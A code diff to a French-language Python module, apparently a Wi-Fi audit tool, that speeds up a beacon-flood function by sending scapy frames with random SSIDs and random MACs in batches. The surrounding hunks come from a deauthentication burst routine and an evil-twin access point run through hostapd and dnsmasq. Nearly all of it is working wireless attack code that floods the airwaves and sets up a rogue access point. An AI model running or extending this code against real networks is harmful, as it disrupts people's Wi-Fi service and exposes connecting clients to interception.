@@ -1,8 +1,8 @@
 """
 Émission : les trois actions qui font vraiment du bruit radio.
 
-Chaque processus lancé (le jumeau) laisse son PID dans audits_wifi/jumeau.pid, pour que
-« arrête le jumeau » puisse réellement le tuer au lieu de simplement l'annoncer.
+Le flood groupe les trames par lots : même effet, bien plus vite. Chaque processus lancé
+laisse son PID dans audits_wifi/jumeau.pid, pour que « arrête le jumeau » puisse le tuer.
 """
 
 import os
@@ -40,22 +40,25 @@ def deauth_en_rafale(iface, bssid, tours=20, nombre=3):
     return tours * nombre
 
 
-def flood_balises(iface, duree=30, prefixe="FreeWiFi"):
+def flood_balises(iface, duree=30, prefixe="FreeWiFi", lot=20):
+    """Émet par lots de `lot` trames toutes les 0,4 s : même effet, bien plus vite."""
     _exiger_scapy()
     fin = time.time() + int(duree)
     emises = 0
     while time.time() < fin:
-        ssid = prefixe + "-" + "".join(random.choices(string.digits, k=4))
-        paquet = (RadioTap()
-                  / Dot11(type=0, subtype=8, addr1="ff:ff:ff:ff:ff:ff",
-                          addr2=str(RandMAC()), addr3=str(RandMAC()))
-                  / Dot11Beacon(cap=0x0411)
-                  / Dot11Elt(ID=0, info=ssid)
-                  / Dot11Elt(ID=1, info=b"\x82\x84\x8b\x96")
-                  / Dot11Elt(ID=3, info=b"\x06"))
-        sendp(paquet, iface=iface, verbose=False)
-        emises += 1
-        time.sleep(0.05)
+        paquets = []
+        for _ in range(lot):
+            ssid = prefixe + "-" + "".join(random.choices(string.digits, k=4))
+            paquets.append(RadioTap()
+                           / Dot11(type=0, subtype=8, addr1="ff:ff:ff:ff:ff:ff",
+                                   addr2=str(RandMAC()), addr3=str(RandMAC()))
+                           / Dot11Beacon(cap=0x0411)
+                           / Dot11Elt(ID=0, info=ssid)
+                           / Dot11Elt(ID=1, info=b"\x82\x84\x8b\x96")
+                           / Dot11Elt(ID=3, info=b"\x06"))
+        sendp(paquets, iface=iface, inter=0.02, verbose=False)
+        emises += lot
+        time.sleep(0.4)
     return emises
 
 
@@ -90,6 +93,7 @@ def jumeau(iface, ssid, canal, amont):
     time.sleep(0.5)
     processus = subprocess.Popen(["hostapd", str(hostapd_conf)])
     (plateforme.dossier_audits() / FICHIER_PID).write_text(str(processus.pid), encoding="utf-8")
+    plateforme.oublier_cache()
     return processus, dossier
 
 
@@ -113,4 +117,5 @@ def arreter_jumeau():
         time.sleep(0.6)
     plateforme._lancer(["pkill", "-f", "dnsmasq -C"], verifier=False)
     fichier.unlink(missing_ok=True)
+    plateforme.oublier_cache()
     return True
